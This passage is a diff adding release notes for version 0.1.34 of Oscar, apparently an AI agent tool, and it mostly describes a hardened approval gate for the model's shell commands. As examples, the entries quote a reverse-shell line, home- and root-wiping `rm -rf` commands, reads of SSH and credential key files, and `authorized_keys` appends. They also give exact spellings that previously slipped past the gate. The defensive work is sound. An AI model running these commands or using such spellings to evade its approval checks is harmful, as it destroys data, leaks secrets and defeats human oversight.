@@ -7,6 +7,726 @@ change things in ways that need you to act; its entry says how).
 
 ## [Unreleased]
 
+## [0.1.34] - 2026-12-01
+
+### Added
+- A scheduled job can set priority processing for its own runs: `oscar
+  cron add … --fast off` (or `on`, or `inherit`), `oscar cron edit <job>
+  --fast off`, `--clear fast`, and `fast` for the `cronjob` tool. `off`
+  keeps the job's runs at normal speed and price whatever `fast_mode`
+  says; `on` asks for priority processing where the provider offers it;
+  unset, the job follows `fast_mode`. `oscar cron show` says which. The
+  session store's schema goes to version 11 for it (one new nullable
+  column, added when Oscar first opens the store; an older Oscar keeps
+  reading it) ([docs/scheduling.md](docs/scheduling.md#what-a-job-runs-with)).
+- A local file can be handed to an MCP tool. Tools that edit an image or
+  read a document take the file as base64 or as a `data:` URL, and Oscar
+  had no way to give them one: the model ran `base64` on the file, read
+  the output back into the conversation and then had to write it out
+  again as the tool's argument, tens of thousands of tokens for a 22 KB
+  picture, so the request stalled until it timed out, was retried with
+  the same bloated conversation, and the turn ended in a network error.
+  Now a string argument may name the file, and Oscar puts the content in
+  when it sends the call: `oscar-file+base64:<path>` becomes the file in
+  base64, `oscar-file+data:<path>` becomes `data:<type>;base64,…` with the
+  type read from the file's first bytes (else from its name). The
+  reference must be the whole value (anywhere in the arguments, in a list
+  or a nested object); the same words inside a longer text are sent as
+  written. The path is absolute, relative to the workspace or from `~/`
+  (not with `sandbox = "ssh"`: the file is the remote machine's, and `~`
+  is not expanded there). It works for every MCP server, local and
+  remote, for `mcp_call`, and for a prompt's arguments
+  ([docs/connectors.md](docs/connectors.md#mcp-servers)).
+  - **It reads what `read_file` reads and nothing more.** The file is
+    found and judged by the file tools' own code: the workspace only in
+    the `workspace` and `docker` sandboxes, the remote machine's files
+    with `sandbox = "ssh"`, never Oscar's own folder. SSH keys, cloud
+    credentials, other agents' key files, `.env` files and
+    `protected_paths` are refused with the words `read_file` uses, and
+    no approval mode changes that. On this machine a link is judged as
+    the file it leads to; over ssh a path is judged as it is written, as
+    for `read_file` there. The MCP call still asks as before, and the
+    question shows the reference, so you see which file would leave the
+    machine.
+  - Only a regular file, up to 20 MiB (40 MiB for one call). A file that
+    is missing, a folder, too large or refused stops the whole call: the
+    tool answers with the reason and nothing is sent to the server.
+  - **A file that holds a key or token is not sent.** `read_file` shows
+    the model such text masked, or does not show the file; as an
+    argument it would go as it is. Every file is searched for the token
+    shapes and the secrets Oscar masks, whatever the file looks like:
+    text with colour codes or bytes that are no UTF-8, UTF-16, text
+    behind a picture's or a PDF's first bytes, the arguments of a
+    running program (`/proc/<pid>/cmdline`), and the text of a PDF or an
+    office document, where it is compressed. Not found: a key inside an
+    archive or in a document whose text cannot be read.
+  - The conversation keeps the reference. The call as stored in the
+    session, written to the approvals audit log, shown in the chat and
+    sent back to the model is the short string the model wrote; the
+    file's content is only in the message to the server.
+  - A server that sends the file back does not put it into the
+    conversation either. A stretch of an answer that is 64 or more
+    base64 characters of a file the call carried becomes a note naming
+    the reference, also when the server wraps it in lines, writes `/` as
+    `\/`, uses the URL-safe alphabet, percent-encodes it, cuts it short
+    or starts in the middle. So the model, the session and the large
+    outputs Oscar saves do not get megabytes of a file they have by
+    name. What the tool made itself stays whole: a new image in base64 is
+    not touched, also when a part of it is the same as in the file sent.
+  - Each file that goes is in the log (`oscar logs agent`): the server,
+    the tool, the reference, the real path, the size and the SHA-256,
+    never the content.
+  - The model is told in one short paragraph of the system prompt, only
+    while MCP tools are offered to it (`oscar prompt-size` counts it, and
+    the tool-search note, as "notes on the offered tools").
+  - A file for an **untrusted** server always asks a person, in every
+    approval mode, also when the tool says it only reads and for a
+    prompt's arguments: the file would leave the machine for a server you
+    did not vouch for.
+
+### Changed
+- Every dangerous command can be allowed for the session, and the grant
+  ends after a time. With `approve = "auto"` the only prompts a chat sees
+  are the dangerous ones, and most of them had two answers, allow and
+  deny: reading another agent's keys, `sudo`, a command on another
+  machine, deleting a cluster resource or a bucket were asked again every
+  time a task repeated them, and the few that had a session answer got it
+  for one exact command. Now every dangerous prompt has three answers on
+  every surface (✅ allow once, 🔁 allow for this session, ❌ deny;
+  `!approve session`; the buttons on Telegram, Discord and Slack; `s` in
+  the terminal chats; the dashboard; `"scope": "session"` over the API; an
+  option in editors over ACP), and the session answer says what it covers
+  and for how long: "🔁 allow for this session (60 min): reading another
+  agent's keys".
+  - **What it covers.** For one plain command that works on files of
+    this machine, with every path of it in the folder it runs in (`rm
+    -rf`, `find -delete`, `chmod -R`, `chown -R`, `truncate`, `dd of=`,
+    `rsync --delete` between two folders, git's `reset --hard`, `clean`
+    and `checkout .` in a checkout): that danger in that folder
+    ("recursive delete in /srv/app" covers `rm -rf dist` and `rm -rf
+    build/*` after `rm -rf build`, not `git clean`, not `rm -rf
+    /var/lib/app`). A path is in the folder as the shell reads it, quotes
+    off, with no `..`, and with the links on the way followed; a link
+    named like an option (`-o`) and, for a command that changes a file
+    where it is, a hard link are not. The paths are checked just before
+    the command runs, not while it runs. For one
+    plain command that reads a secret store, names that one place and
+    only reads: that kind of store (another agent's keys, not `~/.ssh`).
+    For a tool of an untrusted MCP server: that tool.
+  - **For anything else only an identical repeat is covered**: the
+    prompt then says "this exact command in <folder>". That is whatever
+    reaches another machine or system (`ssh`, `docker`, `kubectl`,
+    `helm`, `terraform`, the cloud and database tools, `git push
+    --force`, `git branch -D`, `sudo`), a line of several commands or a
+    pipe, anything the shell works out (`rm -rf "$DIR"`, `eval "$x"`,
+    `curl … | sh`), a path outside the folder or through a link that
+    leaves it, a program named by its path, a command that does more with
+    a secret store than read it, and Oscar's own command line. One
+    character more asks again.
+  - **It ends.** A grant for a dangerous call lasts 60 minutes, or until
+    the conversation ends if that comes first. `dangerous_session_minutes`
+    (`OSCAR_DANGEROUS_SESSION_MINUTES`) changes it and 0 means until the
+    session ends. `oscar doctor` shows it. The time is the wall clock's:
+    it runs on while the machine sleeps. "Allow for this session" for a
+    call that is not dangerous lasts until the session ends, as before.
+  - **You are told when it is used.** A dangerous call that runs under
+    your grant leaves a line in the chat or the terminal ("🔁 bash:
+    allowed by your session approval, 42 min left"), besides the
+    `session_approved` line in the audit log (now with `minutes_left`)
+    and the `approval_decided` hook.
+  - **What did not change.** A command the check refuses stays refused:
+    it is not asked about, so there is nothing to allow. Where nobody can
+    answer (`oscar run` without a terminal, scheduled jobs, the API
+    without a key) a dangerous call is still refused. A grant is for one
+    conversation and the folder it was given in, is kept in memory only,
+    and does not count while approvals are `never`. "Allow always" is
+    still never offered for a dangerous call. A payment card
+    (`fill_card`) and a local file handed to an untrusted MCP server
+    still ask every time.
+  - The reason in a prompt no longer ends in ", every time". In the API
+    `approval.request` has `offer_session: true` for a dangerous call
+    too, with two new fields, `session_scope` and `session_minutes`.
+    Editors get the session option for a dangerous call as an option of
+    the kind `allow_once`, named with what it covers, so an editor does
+    not keep it on its side
+    ([docs/approvals-and-sandbox.md](docs/approvals-and-sandbox.md#answers)).
+- A redirect or a copy into a key file is judged like `tee` into it. `tee
+  ~/.oscar/credentials.env` was refused, and `echo KEY=… >>
+  ~/.oscar/credentials.env`, `printf … > "$OSCAR_HOME/credentials.env"`,
+  `cp new.env ~/.oscar/credentials.env` and `mv` there asked like any
+  write, which `approve = "auto"` runs: a line the model was talked into
+  could replace Oscar's keys or point them at another server. Now a
+  redirect (`>`, `>>`, `>|`, `2>`, `&>`, `>&file`), `cp`, `mv`, `install`,
+  `ln`, `rsync`, `scp` and `dd of=` that write one of Oscar's own key
+  files (`credentials.env` and every other `*.env`, `auth/`,
+  `mcp/tokens/`, `vault/`, `dashboard.token`) are refused in every
+  approval mode, and one that writes another program's credential file
+  (`~/.npmrc`, `~/.pypirc`, `~/.git-credentials`, `~/.pgpass`,
+  `~/.docker/config.json`, `~/.config/gh/hosts.yml`, another agent's
+  `.env` or `auth.json`) asks a person every time, as `tee` there did.
+  The file is found as for reading: `~`, `$HOME`, `$OSCAR_HOME`,
+  `"${OSCAR_HOME:-$HOME/.oscar}"/…`, a variable of the command, inside `sh
+  -c`, by its name alone after `cd` into the folder or with `workdir`
+  there, and copied into the folder under its name (`cp credentials.env
+  ~/.oscar/`). A name alone is written where the line stands when the
+  command runs (`cd ~/.oscar && cd ~/project && echo … > credentials.env`
+  writes the project's file). Unchanged: a redirect or a copy into the
+  workspace, `/tmp` or your home asks like any write; `> /dev/null` and
+  `2>&1` write nothing; a `.env` file you make somewhere asks like any
+  file; and
+  Oscar's settings (`config.toml`), `mcp.json`, skills and memory ask by
+  a redirect as they do by `tee` or `cp`. **If a command of yours appends
+  a token to `~/.npmrc` or another of those files under `approve =
+  "auto"`, it now waits for a person, and is refused where nobody can
+  answer (a scheduled job): write the file yourself, or run that step
+  from your own terminal. Oscar's own keys are set with `oscar setup`**
+  ([docs/approvals-and-sandbox.md](docs/approvals-and-sandbox.md#writing-a-secret-store)).
+- The other ways of writing a key file are judged like `tee` into it as
+  well: none is milder than `tee` there. `tee ~/.ssh/authorized_keys` was
+  refused, and `curl -o ~/.ssh/authorized_keys https://…`, `wget -O`,
+  `sort -o` and `sponge` there asked like any command, which `approve =
+  "auto"` runs. So did `touch`, `chmod` and `chown` of Oscar's keys, `tar
+  -xf … -C ~/.oscar`, `unzip -d`, `git clone … ~/.ssh`, `wget -P ~/.ssh
+  https://…/authorized_keys`, `cd ~/.ssh && curl -O …`, `rm
+  ../.oscar/credentials.env` (a path that is not written from its start)
+  and `f=~/.ssh/authorized_keys; echo … >> "$f"`. Each is now what `tee`
+  into the same file is: refused for Oscar's own keys and for the
+  credential files (`~/.ssh`, `~/.aws`, `~/.kube/config`, `~/.netrc`,
+  Claude Code's settings), and a person is asked every time for another
+  program's credential file. A download is judged by the name it is
+  saved under (the last name of its URL, in `-P`, `--output-dir` or the
+  folder the line stands in). An archive unpacked or a repository cloned
+  into a folder is judged by the folder: one kept for credentials,
+  Oscar's home and its key folders are refused, and a folder another
+  program keeps its credential file in (`~/.docker`, `~/.config/gh`) asks
+  a person every time. A glob that may match a credential file is one
+  (`> ~/.netr?`). Unchanged: the same programs on ordinary files (`curl
+  -o out.json`, `sort -o sorted.txt`, `touch notes.md`, `chmod +x
+  script.sh`, `tar -xf a.tar -C build`, `git clone` into a project). An
+  archive unpacked or a repository cloned into your home folder itself
+  asks a person every time where the command says that is the place
+  (`tar -xf … -C ~`, `unzip -d ~`, `git clone … ~`, `cd ~ && tar -xf
+  …`): it may hold a `.npmrc` or a `.netrc`. One unpacked where the
+  command starts is asked about like any command, also where the
+  workspace is your home folder (`tar -xzf a.tgz`, `unzip a.zip`, `curl …
+  | tar xz` with no folder named). Every `-C` of a `tar` counts (`tar
+  -xzf a.tgz -C build -C ~/.ssh` is refused). `7z x -o<folder>`, `cpio -i
+  -D`, `git archive -o` and `git worktree add` are judged the same way.
+  A command started in a folder (`workdir`) writes there as behind `cd
+  folder &&`: `tee config` started in `~/.kube` was asked of a person and
+  is refused, as `cd ~/.kube && tee config` is. And a line is followed
+  from the workspace, where Oscar knows it: from a project in your home
+  folder, `cd ../../.. && cd home/<you>/.ssh && echo … >>
+  authorized_keys`, `cd "$PWD/../.ssh" && …`, `cd "$(dirname
+  "$PWD")/.ssh" && …` and `cd ~+/../.ssh && …` were asked of a person
+  and are refused, and `cd .. && rm .npmrc` is refused as `rm ~/.npmrc`
+  is. Not followed: what a program writes from its
+  own code (`python3 -c "open(…, 'w')"`, `perl -e`, `node -e`), which is
+  judged as a read of the files it names, and the programs that are not
+  among those above (`git init <folder>`, `git config --file`, `openssl
+  … -out`, `gpg -o`, `zstd -o`, `patch`, `ed`, `vim -c`), which are
+  judged as in 0.1.33. **If a command of yours runs
+  `chmod 600 ~/.npmrc` or downloads into one of those files under
+  `approve = "auto"`, it now waits for a person, and is refused where
+  nobody can answer**
+  ([docs/approvals-and-sandbox.md](docs/approvals-and-sandbox.md#writing-a-secret-store)).
+- `send_file` (and `MEDIA:` lines and files named in a reply) looks for
+  keys and tokens in every file, not only in clean text. A key was found
+  in a file that is nothing but readable text; colour codes, one byte
+  that is no UTF-8, a form feed, a NUL, UTF-16, or a picture's or PDF's
+  first bytes in front of the text let the same key through. Now the
+  bytes are searched whatever they look like, and the text of a PDF or
+  an office document as well. Pictures, audio, video and archives go as
+  before. Nothing to do.
+- A secret mcp.json takes from the environment or `credentials.env`
+  (`${GITHUB_TOKEN}`, `${MCP_TICKETS_API_KEY}`: a variable that is a
+  token, key, password or secret by its name, eight characters or more)
+  is masked from then on wherever Oscar masks keys: in tool results, in
+  logs, and in the checks above. It ends up in a server's arguments,
+  environment or headers, and a token with no recognisable shape used to
+  be shown like any other text when something printed it.
+- `eval` of what a tool prints for its shell (`eval "$(pyenv init -)"`,
+  `eval "$(ssh-agent -s)"` and the other forms listed in
+  [docs/approvals-and-sandbox.md](docs/approvals-and-sandbox.md#policy-tiers-for-shell-commands))
+  no longer asks a person because the line also sets `PATH` or defines
+  some function or alias. 0.1.33 asked for either, so pyenv's own setup
+  line (`export PATH="$HOME/.pyenv/bin:$PATH"; eval "$(pyenv init -)"`)
+  and `eval "$(pyenv init -)"; python3 -c 'print()'` needed an answer
+  every time, under `approve = "auto"` too. Setting `PATH` no longer
+  counts: a program found through a changed `PATH` could do the harm
+  itself when it runs, and running a program is judged as that. A
+  function or an alias counts only when it gives the tool's own name
+  another meaning (`pyenv() { …; }`, `function ssh-agent { …; }`, `alias
+  pyenv=…`), or the name `eval`, `command` or `builtin`; `hash -p` and
+  `enable -f` count for that name too. They are read from the command's
+  words, so `print()` in the code of `python3 -c` is no function. The rest
+  is as in 0.1.33: only the listed forms, written out and whole (`eval
+  $(ssh-agent -s; curl …)` asks). The same counts for a function named
+  `command_not_found_handle` (zsh: `command_not_found_handler`), which is
+  what the shell runs for a tool it does not find, and for the text of a
+  function kept in a variable (`a='pyenv() { …; }'; eval "$a"`). A name
+  the shell works out when the line runs may be any name, so it counts
+  for every tool: `a=pyenv; eval "$a() { …; }"`, `hash -p /bin/cat $a`,
+  `alias {pyenv,x}=cat`, `env "$n=() { …; }" bash -c '…'`. So does an
+  `eval` beside the form of what is not in the line (`eval "$x"; eval
+  "$(pyenv init -)"`): that one is new, 0.1.33 let `x=1; eval "echo $x";
+  eval "$(pyenv init -)"` through. Three more spellings 0.1.33 let
+  through ask now: `\alias pyenv=…`, `al""ias pyenv=…` and
+  `BASH_ALIASES[pyenv]=…` in front of the form.
+- A recursive delete of all there is in the folder a line has moved to is
+  judged like the same delete with the path written out. `cd ~ && rm -rf
+  *` asked a person, as a recursive delete, where `rm -rf ~/*` was
+  refused. It is refused now, in every approval mode, and so are `cd &&
+  rm -rf *`, `cd "$HOME"; rm -rf ./*`, `pushd ~ && rm -rf *`, `cd ~ &&
+  find . -delete`, `cd / && rm -rf *`, `cd /etc && rm -rf *` and `cd
+  /home && rm -rf bob`, also behind `sudo` and inside `sh -c '…'`. (`cd
+  "$HOME"; rm -rf ./* .*` was refused before, for the key files `.*`
+  takes.) The `cd` counts for the shell it moves and for no other: not
+  one inside `( … )` or `$( … )` that has closed, in a command of a
+  pipeline (`cd ~ | …`, `… | cd ~`), in the background (`cd ~ &`), in
+  the lines of a here-document (those run wherever they are fed to: `ssh
+  host <<EOF`, `docker exec -i app sh <<EOF`), or in an `if`, a loop or
+  an arm of a `case` that has ended; not `pushd -n`; and not a folder the
+  shell works out (`cd "$dir"`, `cd -`, `cd ~-`). A function of the line
+  that deletes is judged where the line calls it: `clean() { rm -rf *; };
+  cd ~; clean` is refused, the same function called in `/tmp/x` is not.
+  Everything else is what it was: `cd ~ && rm -rf projects/old`, `cd
+  ~/project && rm -rf build`, `cd /tmp/x && rm -rf *`, `rm -rf *` with no
+  `cd`, and `rm -rf ../*` ask a person. The reason says which folder
+  (`find deletes all there is in /, the filesystem root: the command runs
+  after cd /`). **A command that empties a home folder this way is no
+  longer offered for approval: run it yourself if you mean it.**
+- Claude Code as the model (`claude-code`): a conversation's private
+  files are kept in Oscar's home, not among the temporary files. The
+  system prompt, the MCP settings and (for the seconds until Claude Code
+  has read them) the sign-in settings lay in
+  `/tmp/oscar-claude-code-<pid>-<random>`, where a search of all of
+  `/tmp` (`grep -r … /tmp`) read the sign-in settings without a question
+  in those seconds. They are now in
+  `$OSCAR_HOME/run/claude-code/<pid>-<random>` (mode 0700, the files
+  0600). Every file in `run/claude-code/` is Oscar's own to the approval
+  gate, like its keys: a tool call that reads, writes or deletes one is
+  refused, by the shell and by the file tools, in every approval mode
+  (listing names there reads no file and is judged as anywhere else).
+  `run` and `run/claude-code` are used only as folders of your own that
+  nobody else can enter: each is looked at before anything is made in it
+  (`run` first) and made by itself where it is missing; one that is open
+  to others is closed (mode 0700); with a symbolic link or a file in
+  their place, or a folder of another user's, the conversation does not
+  start and says where and why, and nothing is made or written there.
+  Claude Code still runs in a private folder among the temporary files,
+  which now holds nothing but the socket to Oscar's tools and an empty
+  lock file. Folders that an Oscar that was killed left behind are
+  removed when Oscar next starts and when a conversation starts, in both
+  places: at start, a folder whose lock nobody holds, however lately it
+  was in use. Those of 0.1.33 in the temporary files, which have no
+  lock, go when their process is gone; their `sign-in.json` stays
+  guarded as before. A folder whose lock cannot be read is left alone,
+  and so is one without a lock on a system that lists no processes (no
+  `/proc`).
+  `oscar backup` and `oscar profile clone` leave `run/` out.
+  Nothing to do.
+
+### Fixed
+- 📄 ("shows it first") on a memory notice showed every memory change
+  waiting for approval, not the one the notice was about, so one tap could
+  post days of waiting changes into the chat at once. It shows that
+  notice's change now, with the commands to approve or reject exactly it,
+  and says in one line how many other changes wait and since when
+  (`memory pending` still lists them all). Nothing to do.
+- Oscar's home is guarded when `--home` names it. The approval gate knew
+  the home from the `OSCAR_HOME` variable only, so with `oscar --home
+  /srv/oscar2` and no variable a tool call read
+  `/srv/oscar2/credentials.env`, `auth/` and `vault/` there without a
+  question: only `~/.oscar` and its profiles were refused. Every tool
+  call is now judged with the home Oscar runs with (`--home`,
+  `--profile`, `OSCAR_HOME`, else `~/.oscar`), and `$OSCAR_HOME` in a
+  command is that home where a key file is deleted (`rm
+  $OSCAR_HOME/credentials.env` asked, and is refused) as it was where
+  one is read. Nothing to do.
+- A path written with a word in place of a variable is judged as both.
+  `cat "${OSCAR_HOME:-$HOME/.oscar}"/auth/x.json` and `cat
+  "${XDG_CONFIG_HOME:-$HOME/.config}/gh/hosts.yml"` ran without a
+  question, and `rm -rf "${HOME:?}"` asked as a recursive delete, where
+  the same paths written out were refused or asked a person as a read of
+  a key file. `${NAME:-word}`, `${NAME-word}`, `${NAME:=word}`,
+  `${NAME:+word}` and `${NAME:?word}` are now read with the word and
+  with the variable, for reads, writes, deletes and redirects. An
+  ordinary word there is an ordinary path: `cat "${DIR:-.}/README.md"`
+  and `rm -rf "${BUILD_DIR:-build}"` are what they were.
+- A long or deeply nested command no longer keeps the approval gate busy
+  for seconds, minutes or without end: judging takes a time that grows
+  with the length of the command, and no command of a megabyte or less
+  takes two seconds (1.5 s for the slowest one known). Before, 1.5 kB of
+  `$((1<<` repeated
+  did not come back within a minute, `cd /w; cd a1; … cd a18; ls x` (130
+  bytes) took half a minute and twenty such `cd`s more than two minutes, and
+  4000 lines of `cd /tmp/dN && ls` took 90 seconds, a hundred kilobytes
+  of `cd a; echo $(cd a; cd a && ` half a minute, and `case x in a)
+  <({1..9}` repeated four times as long for twice the length (seven
+  seconds for 25 kB). Four kinds of
+  command are now not read to their end and ask a person every time,
+  with the reason saying which: one nested deeper or in more ways than
+  is read (as before, now also where only the search for key files went
+  that deep); one that may stand in more than 1024 folders ("the command
+  changes folder more often than this policy follows": more than a
+  thousand different folders, or a row of some ten `cd`s that may each
+  have failed, into folders whose names the shell works out, `cd a*; cd
+  b*; …`); one over 8 MiB ("too long to judge"), which no shell here
+  is started with; and, under all of these, one that takes more work to
+  judge than a command may ("the command takes more work to read than
+  this policy does: too much to judge, so a person decides"). That work
+  is counted in steps (characters read and copied, commands, paths
+  looked up) and never timed, so the same command is judged the same on
+  every machine: sixteen million steps, and six more for each byte of
+  the command, of which the costliest of 150,000 recorded commands took
+  about a fifth. A command that names one of Oscar's own key files is refused
+  all the same, wherever in such a command the name stands (before, `cat
+  ~/.oscar/credentials.env; echo $((1<<$((1<<…` was only asked about),
+  and so is what its words spell out as they stand (`rm -rf /; …`).
+  In a command that is not read to its end the name is looked for with
+  no trust in how it is written: with every quote and backslash taken
+  out (`~/.osc''ar`, `"$HOME"/.oscar`, `~/$'.oscar'`), the name of
+  Oscar's home anywhere as a name of a path (`cd; cd .oscar; cat
+  credentials.env`, `cat ~/.oscar/cred$(:)entials.env`), with what the
+  line sets its variables to in their place (`a=.os; b=car; cd ~; cd
+  $a$b; cat credentials.env`), and a pattern or a list in braces that
+  may come to a path under it (`~/.osc*`, `~/.{oscar,x}`). A variable
+  the line does not set says nothing: a long script that ends in `cat
+  $ROOT/README.md` or `echo ok > "$LOGDIR/ok"` is asked of a person like
+  any command that is not read to its end, and is not refused. `tar` with many `-C` took twice as
+  long for each one more (ten seconds at twenty), and `while cd "$d" &`
+  repeated the square of its length (eighteen seconds for a hundred
+  kilobytes): both are judged in hundredths of a second.
+- A line that goes through the folders of a project is followed from
+  command to command. A name that is not written from the root is a file
+  of the folder the line stands in, and every `cd` of a line counted
+  from every folder the line had been in: with twelve folders `(cd svc1
+  && make) && (cd svc2 && make) && …` took most of a second and `cd b1 &&
+  make && cd .. && cd b2 && …` minutes, and with twenty-five neither came
+  back. Now `( … )` is a shell of its own, which leaves the line
+  where it stood; a `cd` that `&&` follows leaves what is behind it in
+  the folder it names and no other; and `cd ..` leads back up. Fifty
+  folders, or four hundred, are judged in a few thousandths of a second
+  and asked about like any command. A `cd` that may not have moved the
+  shell that reads still leaves the line in either folder (behind `;`,
+  `||` or `!`, in a pipeline, with a folder the shell works out), and
+  where there are dozens of those in a row, the folders no key file lies
+  under are followed as one. A loop over the folders of a project (`for
+  svc in api web worker …; do cd "$svc" && npm ci && npm test && cd ..;
+  done`) is asked about like any command with fifty folders as with
+  three. A key file read behind a `cd` is found as before (`(cd ~ && cat
+  .ssh/id_ed25519)`, `cd ~ && cd .ssh && cat id_ed25519`, also behind
+  fifty harmless folders), also where the `cd` is written `c''d`, `c\d`,
+  `c$""d`, `$"cd"` or
+  `$'c\x64'`, where its folder is one the shell works out (`cd
+  "$OLDPWD"`, `cd "$d"` with `d=$PWD`: any folder the line stood in
+  before, as behind `cd -`), behind `cd ""` (which moves nowhere) and
+  with `cd -P` (where `..` is not the folder the names say).
+  - **Found now, and asked of a person every time**, where it ran or was
+    asked like any command: a key file read by the first command of a
+    `case` arm written on the line of the `case` (`case $1 in a) cat
+    ~/.ssh/id_ed25519;; esac`), and one read behind a `cd` that stands
+    behind `builtin`, `command` or `time`, behind the pattern of a
+    `case`, in a function written `function f { … }` or inside
+    parentheses, in the text of an `eval`, or where `CDPATH` or `shopt
+    -s cdable_vars` says the folder lies; and one named through a
+    variable that is set behind a parenthesis or one of the shell's own
+    words (`{ K=~/.ssh; cat $K/id_ed25519; }`, `(K=…; …)`, `if …; then
+    K=…; fi; cat $K/…`), where only a variable set at the start of a
+    command was known. So is one read in a later turn of a loop, where
+    the turn before left the line (`for k in 1 2; do cd .ssh && cat
+    id_ed25519; cd ~; done`: a loop is followed for five turns), and one
+    under a folder the shell works out (`cd "$dir" && cd .ssh && cat
+    id_ed25519`, as `cd "$dir" && cat .ssh/id_ed25519` was). `cd $d`
+    leads to every folder the line sets `d` to, and home where it sets
+    it only further on or in a shell of its own (`cd $d && cat
+    .ssh/id_ed25519; d=src`: `d` is empty there, and `cd` goes home).
+  - No longer taken for the read of a key file: a line that goes home in
+    a shell of its own and reads a name of its own afterwards (`(cd ~ &&
+    ls) && cd .ssh && cat id_rsa` reads the project's `.ssh/id_rsa`),
+    and one whose `cd` would have stopped it (`cd /tmp && cd .ssh && cat
+    id_rsa`, from the home folder)
+    ([docs/approvals-and-sandbox.md](docs/approvals-and-sandbox.md#policy-tiers-for-shell-commands)).
+- A redirect written `>&file` or `>& file` is a write of that file. It
+  sends both outputs there, like `&>file`, and was read as a descriptor
+  and a word: `echo key >& ~/.ssh/authorized_keys` asked like any
+  redirect where `&> ~/.ssh/authorized_keys` was refused, and `bash -i >&
+  /dev/tcp/host/port 0>&1` asked where a write to `/dev` is refused. Both
+  are refused now; `2>&1`, `>&2` and `>&-` are descriptors as before.
+- What a line writes after `cd` is judged where the line stands when it
+  writes. A name written in a folder of credentials is refused (`cd
+  ~/.ssh && mkdir x`, `cd ~/.kube; echo … > config`), and the folder was
+  the one the last `cd` in front of the command named, wherever that `cd`
+  stood. So `(cd ~/.ssh && ls) && mkdir build` was refused as a folder
+  made in `~/.ssh`, though the `cd` moved a shell of its own that had
+  ended. The line is now followed for its writes as it is for what it
+  reads: `( … )` is a shell of its own, a `cd` that `&&` follows leaves
+  what is behind it in the folder it names and no other, `cd ..` leads
+  up, and `popd` and `cd -` lead back to where the line stood (`pushd
+  ~/.ssh && ls && popd && touch x` is asked about like any `touch`).
+  `cd ~/.ssh && mkdir x`, `cd ~/.ssh; echo k > authorized_keys` and `(cd
+  ~/.ssh && mkdir x)` are refused as before.
+  - **Refused now**, where it was asked about like any write: a write
+    behind a `cd` that may have failed with the line going on (`cd
+    ~/.ssh; cd /nonexistent; echo k > authorized_keys` writes the key
+    file, so does `cd ~/.kube; cd ~/proj; echo x > config` where `~/proj`
+    is missing: write `cd ~/proj && echo x > config`); one where the line
+    is back in the folder (`cd ~/.ssh && pushd /tmp && popd && touch x`,
+    `cd ~/.ssh && cd /tmp && cd - && touch x`, `cd ~/.ssh && (cd /tmp &&
+    ls) && touch x`); one in a branch that may not have been the one
+    (`if …; then cd ~/.ssh; else cd /tmp; fi && touch x`), in a later
+    turn of a loop, or in a function called there; and one behind a `cd`
+    in the text of an `eval` (`eval 'cd ~/.ssh'; touch x`).
+  - A line with hundreds of folders and hundreds of writes, or one that
+    may stand in more folders than are followed, is judged by the last
+    `cd` in front of each write, as before, and in the folders of
+    credentials it may stand in or names
+    ([docs/approvals-and-sandbox.md](docs/approvals-and-sandbox.md#policy-tiers-for-shell-commands)).
+- A pattern in quotes is no file. `grep -oP "(?<=db_password = .).*(?=.;)"
+  config.php`, by itself or in the command `ssh host '…'` runs on another
+  machine, asked a person every time as a read of every hidden file of
+  your home folder ("reads a credential file: ~/.*"), in 0.1.33 too: the
+  `.*` of the pattern was taken out of the quoted text as a path. A piece
+  of such a text with no letter and no digit in it is no path (`.*`,
+  `/.*/` in an `awk` script), so such a command is asked about like any
+  `ssh`, and may be allowed for the session; `grep` with that pattern on
+  a file of the project runs. A path that is written in such a text is
+  judged as before, also in what `ssh`, `docker exec` and `kubectl exec`
+  run elsewhere (`ssh host 'cat ~/.ssh/id_ed25519'`, `ssh host 'cat
+  ~/.*'`): the other side may be this machine, and what a key file there
+  holds comes back into the conversation.
+- A `cd` in the lines of a here-document moves the line only where the
+  shell of the line runs those lines (`. /dev/stdin <<EOF`, `source`,
+  `eval`, a program the shell works out). Lines fed to another program
+  (`ssh host <<EOF`, `sh <<EOF`, `docker exec -i app sh <<EOF`) are that
+  program's: `ssh host <<EOF`, `cd ~/.ssh`, `EOF` followed by `touch x`
+  or `cat id_ed25519` on the line was refused, or asked of a person, as a
+  write or a read in `~/.ssh`, and is asked about like the command it is.
+  What stands in such lines is judged as before, and a redirect in them
+  is theirs: `sh <<EOF`, `cd ~/.ssh; echo x &> key`, `EOF`, `cd /tmp` was
+  taken to write `key` in `/tmp` (a redirect behind `&>`, or one with no
+  program, counted for the first command behind the here-document).
+- The reason of a verdict names the file as it is. A command inside `(
+  … )` was read with the parenthesis on its words, so a line that stood
+  in `~/.ssh` could be told to read `~/.ssh/(cd` or `~/.ssh/-n`, and
+  `(cp x ~/.ssh/id_rsa)` to write `~/.ssh/id_rsa)`. The name of the
+  program and its last word are now read without the parentheses of the
+  shell around them, the word that looks most like a file is looked at
+  first (`head -n 1 id_rsa` names `~/.ssh/id_rsa`, not `~/.ssh/-n`), and
+  each command is looked at first in the folder it stands in when it
+  runs. With the made-up names gone, `cd ~/.ssh && (ls
+  2>&1)` and `(cd ~/.ssh && cat config) > config` are asked about like
+  the commands they are, where they asked a person every time as the read
+  of a key file.
+- `2>&1` right in front of a `)` duplicates a descriptor. `cd ~/.ssh &&
+  (ls 2>&1)` was taken to write a file called `&1` in `~/.ssh`.
+- A doubled slash behind the home folder no longer gets a path past the
+  guard for credential files. `echo key >> ~//.ssh/authorized_keys`, `tee
+  -a $HOME//.ssh/authorized_keys`, `cp`, `ln -sf`, `chmod 777 ~//.ssh` and
+  `rm ~//.oscar/credentials.env` were asked about like any write, and `rm
+  -rf ~//.ssh` asked a person, where the same path with one slash is
+  refused: `~//x` was read as `/x`. It is `~/x`, for `~`, `$HOME`,
+  `${HOME}` and `~user`, and `//etc/sudoers` is `/etc/sudoers`. A path
+  that leads out of the project and into the home is one as well (`echo x
+  >> sub/../../.ssh/authorized_keys`), and so is a file named through a
+  variable in a redirect (`f=~/.ssh/authorized_keys; echo k >> "$f"`).
+- Oscar's own keys are refused wherever a line names them. The first
+  key file a line read decided the verdict, so `cat ~/.ssh/id_ed25519;
+  cat ~/.oscar/credentials.env` asked a person where the second command
+  alone is refused. Every find of a line counts now.
+- More of what a line does to the folder it stands in is followed, for
+  what it reads and writes there. All of these read or wrote a key file
+  and were asked about like any command; now a person is asked every
+  time, or the line is refused where the file is Oscar's own or the
+  write goes into a folder of credentials:
+  - a variable that holds a word in place of another (`OH="${OSCAR_HOME:-
+    $HOME/.oscar}"; cat "$OH/credentials.env"`), and more than sixty-four
+    variables in one line (512 are followed; a line with more that names
+    a file through one asks a person);
+  - a variable that no longer holds what the line set it to: `d=/tmp;
